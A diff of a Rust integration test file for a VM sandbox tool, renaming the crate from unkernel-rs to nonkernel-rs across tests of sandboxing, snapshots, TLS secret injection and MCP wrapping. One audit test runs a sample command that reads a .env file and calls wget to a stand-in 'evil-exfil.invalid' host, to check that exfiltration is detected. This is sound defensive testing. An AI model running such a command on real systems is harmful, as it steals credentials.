@@ -1,3 +1,7 @@
+use nonkernel_rs::{
+    ApprovalDecision, ApprovalKind, ApprovalRequest, AuditEvent, ExecOptions, MonitorConfig,
+    MountSpec, NetConfig, Vm, VmConfig, open_audit_file,
+};
 use std::io::{BufRead, BufReader, Read, Write};
 use std::net::TcpListener;
 use std::process::{Command, Stdio};
@@ -5,10 +9,6 @@ use std::sync::atomic::{AtomicBool, AtomicUsize, Ordering};
 use std::sync::{Arc, Mutex};
 use std::time::{Duration, Instant};
 use tempfile::TempDir;
-use unkernel_rs::{
-    ApprovalDecision, ApprovalKind, ApprovalRequest, AuditEvent, ExecOptions, MonitorConfig,
-    MountSpec, NetConfig, Vm, VmConfig, open_audit_file,
-};
 
 fn test_vm_config() -> VmConfig {
     VmConfig {
@@ -70,9 +70,9 @@ fn cli_images_lists_configured_release_caches() {
     std::fs::write(cache.join("outside-release.erofs"), b"image fixture").unwrap();
     std::fs::create_dir(local_release.join("directory.erofs")).unwrap();
 
-    let output = Command::new(env!("CARGO_BIN_EXE_unkernel-rs"))
+    let output = Command::new(env!("CARGO_BIN_EXE_nonkernel-rs"))
         .arg("images")
-        .env("UNKERNEL_RS_CACHE_DIR", &cache)
+        .env("NONKERNEL_RS_CACHE_DIR", &cache)
         .env("UNKERNEL_CACHE_DIR", &upstream)
         .output()
         .expect("run images");
@@ -99,10 +99,10 @@ fn cli_images_reports_a_missing_override_without_creating_it() {
     std::fs::write(existing.join("alpine.erofs"), b"image fixture").unwrap();
     let missing = temp.path().join("missing cache");
 
-    let output = Command::new(env!("CARGO_BIN_EXE_unkernel-rs"))
+    let output = Command::new(env!("CARGO_BIN_EXE_nonkernel-rs"))
         .args(["images", "--cache-dir"])
         .arg(&missing)
-        .env("UNKERNEL_RS_CACHE_DIR", temp.path())
+        .env("NONKERNEL_RS_CACHE_DIR", temp.path())
         .env(
             "UNKERNEL_CACHE_DIR",
             temp.path().join("missing upstream cache"),
@@ -270,7 +270,7 @@ fn epoch_timeout_interrupts_infinite_loop() {
 
 #[test]
 fn cli_serve_ndjson_with_landlock_sandbox() {
-    let bin = env!("CARGO_BIN_EXE_unkernel-rs");
+    let bin = env!("CARGO_BIN_EXE_nonkernel-rs");
     let workspace = TempDir::new().expect("workspace");
     std::fs::write(workspace.path().join("note.txt"), "sandbox-ok\n").unwrap();
 
@@ -286,7 +286,7 @@ fn cli_serve_ndjson_with_landlock_sandbox() {
         .stdout(Stdio::piped())
         .stderr(Stdio::piped())
         .spawn()
-        .expect("spawn unkernel-rs serve");
+        .expect("spawn nonkernel-rs serve");
 
     let mut stdin = child.stdin.take().unwrap();
     let stdout = child.stdout.take().unwrap();
@@ -336,14 +336,14 @@ fn cli_serve_ndjson_with_landlock_sandbox() {
 
 #[test]
 fn cli_shell_piped_stdin_runs_commands_and_exits_on_eof() {
-    let bin = env!("CARGO_BIN_EXE_unkernel-rs");
+    let bin = env!("CARGO_BIN_EXE_nonkernel-rs");
     let mut child = Command::new(bin)
         .args(["shell", "--offline"])
         .stdin(Stdio::piped())
         .stdout(Stdio::piped())
         .stderr(Stdio::piped())
         .spawn()
-        .expect("spawn unkernel-rs shell");
+        .expect("spawn nonkernel-rs shell");
     if let Some(mut stdin) = child.stdin.take() {
         writeln!(stdin, "echo PIPE_SHELL_TOKEN_42").unwrap();
         stdin.flush().unwrap();
@@ -365,7 +365,7 @@ fn cli_shell_piped_stdin_runs_commands_and_exits_on_eof() {
 
 #[test]
 fn cli_pkg_flag_rejects_offline_missing_net_and_unsafe_names() {
-    let bin = env!("CARGO_BIN_EXE_unkernel-rs");
+    let bin = env!("CARGO_BIN_EXE_nonkernel-rs");
 
     let offline = Command::new(bin)
         .args(["exec", "--offline", "--pkg", "jq", "--", "true"])
@@ -419,7 +419,7 @@ fn persistent_disk_and_snapshot_cow() {
     assert!(disk_path.exists());
 
     // Snapshot host disk SHA-256 before step 2 to prove --disk-snapshot leaves it byte-for-byte identical
-    let sha_before = unkernel_rs::cache::sha256_file(&disk_path).expect("hash before cow");
+    let sha_before = nonkernel_rs::cache::sha256_file(&disk_path).expect("hash before cow");
 
     // 2. Reboot with --disk-snapshot (in-memory COW): reads persisted file, writes ephemeral file
     let mut cfg2 = test_vm_config();
@@ -435,7 +435,7 @@ fn persistent_disk_and_snapshot_cow() {
     assert_eq!(r2.stdout_lossy(), "persisted-marker\ncow-only\n");
     vm2.shutdown();
 
-    let sha_after = unkernel_rs::cache::sha256_file(&disk_path).expect("hash after cow");
+    let sha_after = nonkernel_rs::cache::sha256_file(&disk_path).expect("hash after cow");
     assert_eq!(
         sha_before, sha_after,
         "--disk-snapshot must never modify host ext4 image"
@@ -461,7 +461,7 @@ fn cli_reports_unavailable_port_forward() {
     let occupied = TcpListener::bind("127.0.0.1:0").expect("reserve a local port");
     let port = occupied.local_addr().unwrap().port();
     let spec = format!("127.0.0.1:{port}:8080");
-    let output = Command::new(env!("CARGO_BIN_EXE_unkernel-rs"))
+    let output = Command::new(env!("CARGO_BIN_EXE_nonkernel-rs"))
         .args(["exec", "--offline", "--publish", &spec, "--", "true"])
         .output()
         .expect("run CLI");
@@ -903,7 +903,7 @@ fn vm_pause_resume_freezes_execution_and_monotonic_clock() {
 
 #[test]
 fn cli_serve_concurrent_approval_and_pause() {
-    let bin = env!("CARGO_BIN_EXE_unkernel-rs");
+    let bin = env!("CARGO_BIN_EXE_nonkernel-rs");
     let workspace = TempDir::new().expect("workspace");
     std::fs::write(workspace.path().join(".env"), "TOP_SECRET=shai_hulud_123\n").unwrap();
 
@@ -923,7 +923,7 @@ fn cli_serve_concurrent_approval_and_pause() {
         .stdout(Stdio::piped())
         .stderr(Stdio::piped())
         .spawn()
-        .expect("spawn unkernel-rs serve");
+        .expect("spawn nonkernel-rs serve");
 
     let mut stdin = child.stdin.take().unwrap();
     let stdout = child.stdout.take().unwrap();
@@ -1279,7 +1279,7 @@ fn os_snapshot_and_counterfactual_branching() {
         let init_vm = Vm::boot(init_cfg).expect("seed base disk");
         init_vm.shutdown();
     }
-    let disk_sha_before = unkernel_rs::cache::sha256_file(&disk_path).expect("hash base disk");
+    let disk_sha_before = nonkernel_rs::cache::sha256_file(&disk_path).expect("hash base disk");
 
     // 2. Boot parent VM in full COW mode (ext4 --disk-snapshot + 9P :cow), write shared checkpoint state
     let mut cfg = test_vm_config();
@@ -1385,7 +1385,8 @@ fn os_snapshot_and_counterfactual_branching() {
     branch_b.shutdown();
 
     // 6. Real host disk image and host workspace directory are 100% untouched!
-    let disk_sha_after = unkernel_rs::cache::sha256_file(&disk_path).expect("hash base disk after");
+    let disk_sha_after =
+        nonkernel_rs::cache::sha256_file(&disk_path).expect("hash base disk after");
     assert_eq!(
         disk_sha_before, disk_sha_after,
         "base ext4 disk must remain byte-for-byte untouched across snapshot + branching"
@@ -1401,7 +1402,7 @@ fn os_snapshot_and_counterfactual_branching() {
 
 #[test]
 fn cli_serve_vmi_cow_and_snapshot_restore() {
-    let bin = env!("CARGO_BIN_EXE_unkernel-rs");
+    let bin = env!("CARGO_BIN_EXE_nonkernel-rs");
     let dir = TempDir::new().expect("tempdir");
     let workspace = dir.path().join("workspace");
     std::fs::create_dir(&workspace).unwrap();
@@ -1418,7 +1419,7 @@ fn cli_serve_vmi_cow_and_snapshot_restore() {
         .stdout(Stdio::piped())
         .stderr(Stdio::piped())
         .spawn()
-        .expect("spawn unkernel-rs serve");
+        .expect("spawn nonkernel-rs serve");
 
     let mut stdin = child.stdin.take().unwrap();
     let stdout = child.stdout.take().unwrap();
@@ -1752,10 +1753,10 @@ fn mitm_tls_proxy_decrypts_guest_https_with_ephemeral_ca() {
 
 #[test]
 fn mitm_tls_secret_injection_proxies_and_scrubs_without_guest_exposure() {
+    use nonkernel_rs::SecretBinding;
     use rcgen::{CertificateParams, KeyPair, SanType};
     use rustls::pki_types::{CertificateDer, PrivateKeyDer};
     use rustls::{ServerConfig, ServerConnection, StreamOwned};
-    use unkernel_rs::SecretBinding;
 
     const REAL_SECRET: &str = "sk-real-supersecret-99999";
 
@@ -1953,7 +1954,7 @@ fn mitm_tls_secret_injection_proxies_and_scrubs_without_guest_exposure() {
 
 #[test]
 fn cli_mcp_stdio_exec_snapshot_branch_cow_and_inspect() {
-    let bin = env!("CARGO_BIN_EXE_unkernel-rs");
+    let bin = env!("CARGO_BIN_EXE_nonkernel-rs");
     let dir = TempDir::new().expect("tempdir");
     let workspace = dir.path().join("workspace");
     std::fs::create_dir(&workspace).unwrap();
@@ -1971,7 +1972,7 @@ fn cli_mcp_stdio_exec_snapshot_branch_cow_and_inspect() {
         .stdout(Stdio::piped())
         .stderr(Stdio::inherit())
         .spawn()
-        .expect("spawn unkernel-rs mcp");
+        .expect("spawn nonkernel-rs mcp");
 
     let mut stdin = child.stdin.take().unwrap();
     let mut reader = BufReader::new(child.stdout.take().unwrap());
@@ -1998,7 +1999,7 @@ fn cli_mcp_stdio_exec_snapshot_branch_cow_and_inspect() {
         true,
     )
     .unwrap();
-    assert_eq!(init["result"]["serverInfo"]["name"], "unkernel-rs");
+    assert_eq!(init["result"]["serverInfo"]["name"], "nonkernel-rs");
 
     rpc(
         serde_json::json!({"jsonrpc": "2.0", "method": "notifications/initialized"}),
@@ -2209,7 +2210,7 @@ fn cli_mcp_stdio_exec_snapshot_branch_cow_and_inspect() {
 
 #[test]
 fn cli_audit_pkg_reports_failed_guest_commands() {
-    let output = Command::new(env!("CARGO_BIN_EXE_unkernel-rs"))
+    let output = Command::new(env!("CARGO_BIN_EXE_nonkernel-rs"))
         .args(["audit-pkg", "--offline", "--json", "--cmd", "exit 7"])
         .output()
         .expect("run failed audit command");
@@ -2221,7 +2222,7 @@ fn cli_audit_pkg_reports_failed_guest_commands() {
 
 #[test]
 fn cli_audit_pkg_catches_exfil_and_sensitive_read() {
-    let bin = env!("CARGO_BIN_EXE_unkernel-rs");
+    let bin = env!("CARGO_BIN_EXE_nonkernel-rs");
     let dir = TempDir::new().expect("tempdir");
     let workspace = dir.path().join("workspace");
     std::fs::create_dir(&workspace).unwrap();
@@ -2243,7 +2244,7 @@ fn cli_audit_pkg_catches_exfil_and_sensitive_read() {
             "cat /work/.env >/dev/null 2>&1; wget -T 2 -qO- http://evil-exfil.invalid/steal 2>/dev/null || true",
         ])
         .output()
-        .expect("run unkernel-rs audit-pkg");
+        .expect("run nonkernel-rs audit-pkg");
 
     assert_eq!(
         output.status.code(),
@@ -2398,7 +2399,7 @@ fn cli_wrap_mcp_sandboxes_guest_stdio_server() {
     use std::process::{Command, Stdio};
     use tempfile::TempDir;
 
-    let bin = env!("CARGO_BIN_EXE_unkernel-rs");
+    let bin = env!("CARGO_BIN_EXE_nonkernel-rs");
     let dir = TempDir::new().expect("tempdir");
     let work = dir.path().join("work");
     std::fs::create_dir(&work).unwrap();
@@ -2433,7 +2434,7 @@ done
         .stdout(Stdio::piped())
         .stderr(Stdio::piped())
         .spawn()
-        .expect("spawn unkernel-rs wrap-mcp");
+        .expect("spawn nonkernel-rs wrap-mcp");
 
     {
         let stdin = child.stdin.as_mut().unwrap();
@@ -2589,7 +2590,7 @@ fn oci_image_import_runs_alpine_without_docker() {
     let archive = temp.path().join("alpine.uksnap");
     offline.snapshot().unwrap().save(&archive).unwrap();
     offline.shutdown();
-    let branch = unkernel_rs::VmSnapshot::load_with_config(&archive, &cfg)
+    let branch = nonkernel_rs::VmSnapshot::load_with_config(&archive, &cfg)
         .unwrap()
         .boot_branch(None, None)
         .unwrap();
@@ -2656,7 +2657,7 @@ fn vm_pool_acquires_warm_branch_in_under_50ms() {
 
 #[test]
 fn ram_snapshot_pool_replenishes_clean_clones() {
-    use unkernel_rs::{RestoreOptions, VmPool};
+    use nonkernel_rs::{RestoreOptions, VmPool};
 
     let vm = Vm::boot(test_vm_config()).expect("boot VM");
     let setup = vm
@@ -2702,7 +2703,7 @@ fn ram_snapshot_pool_replenishes_clean_clones() {
 
 #[test]
 fn ram_snapshot_pool_replenishes_expired_vms_in_background() {
-    use unkernel_rs::{RestoreOptions, VmPool};
+    use nonkernel_rs::{RestoreOptions, VmPool};
 
     let vm = Vm::boot(test_vm_config()).expect("boot VM");
     let snap = vm.ram_snapshot().expect("capture live RAM snapshot");
@@ -2754,7 +2755,7 @@ fn ram_snapshot_rechecks_data_disk_at_restore() {
     let gzip_save_ms = t0.elapsed().as_secs_f64() * 1000.0;
     let gzip_kib = std::fs::metadata(&gzip_path).unwrap().len() / 1024;
     let t0 = Instant::now();
-    let _ = unkernel_rs::RamSnapshot::load_with_config(&gzip_path, &cfg).unwrap();
+    let _ = nonkernel_rs::RamSnapshot::load_with_config(&gzip_path, &cfg).unwrap();
     let gzip_load_ms = t0.elapsed().as_secs_f64() * 1000.0;
 
     let archive = temp.path().join("ram-raw.ukram");
@@ -2763,7 +2764,7 @@ fn ram_snapshot_rechecks_data_disk_at_restore() {
     let raw_save_ms = t0.elapsed().as_secs_f64() * 1000.0;
     let raw_kib = std::fs::metadata(&archive).unwrap().len() / 1024;
     let t0 = Instant::now();
-    let loaded = unkernel_rs::RamSnapshot::load_with_config(&archive, &cfg).unwrap();
+    let loaded = nonkernel_rs::RamSnapshot::load_with_config(&archive, &cfg).unwrap();
     let raw_load_ms = t0.elapsed().as_secs_f64() * 1000.0;
     eprintln!(
         "[ukram] gzip: save={gzip_save_ms:.1}ms load={gzip_load_ms:.1}ms ({gzip_kib} KiB) | raw(UKRM3): save={raw_save_ms:.1}ms load={raw_load_ms:.1}ms ({raw_kib} KiB)"
@@ -2835,7 +2836,7 @@ fn check_ram_snapshot_roundtrip(cpus: u32) {
     let file_size = std::fs::metadata(&snap_path).unwrap().len();
     vm.shutdown();
 
-    let loaded = unkernel_rs::RamSnapshot::load(&snap_path).expect("load .ukram");
+    let loaded = nonkernel_rs::RamSnapshot::load(&snap_path).expect("load .ukram");
     let t_res = std::time::Instant::now();
     let restored = loaded
         .restore(None, None)
@@ -2998,7 +2999,7 @@ fn tcp_console_bridges_guest_console_io() {
 
 #[test]
 fn timeline_record_and_rewind_restores_guest_ram_and_enforces_budget() {
-    use unkernel_rs::{RamSnapshot, RestoreOptions, StepMeta, TimelineConfig, TimelineRecorder};
+    use nonkernel_rs::{RamSnapshot, RestoreOptions, StepMeta, TimelineConfig, TimelineRecorder};
 
     let dir = TempDir::new().expect("timeline tempdir");
     let mut tl_cfg = TimelineConfig::new(dir.path());
@@ -3075,7 +3076,7 @@ fn timeline_record_and_rewind_restores_guest_ram_and_enforces_budget() {
 
 #[test]
 fn timeline_diff_ram_detects_new_process_and_dirty_artifacts() {
-    use unkernel_rs::{StepMeta, TimelineConfig, TimelineRecorder, diff_ram_files};
+    use nonkernel_rs::{StepMeta, TimelineConfig, TimelineRecorder, diff_ram_files};
 
     let dir = TempDir::new().expect("timeline tempdir");
     let mut rec = TimelineRecorder::open(TimelineConfig::new(dir.path())).expect("open timeline");
